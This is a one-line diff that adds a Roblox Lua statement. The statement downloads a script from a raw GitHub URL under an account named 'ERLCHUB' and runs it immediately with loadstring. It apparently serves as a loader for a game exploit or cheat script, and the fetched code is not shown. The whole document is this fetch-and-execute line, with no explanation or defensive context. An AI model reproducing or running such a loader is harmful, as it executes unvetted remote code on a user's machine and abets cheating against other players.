@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/ERLCHUB/PlanB/refs/heads/main/PlanB"))()
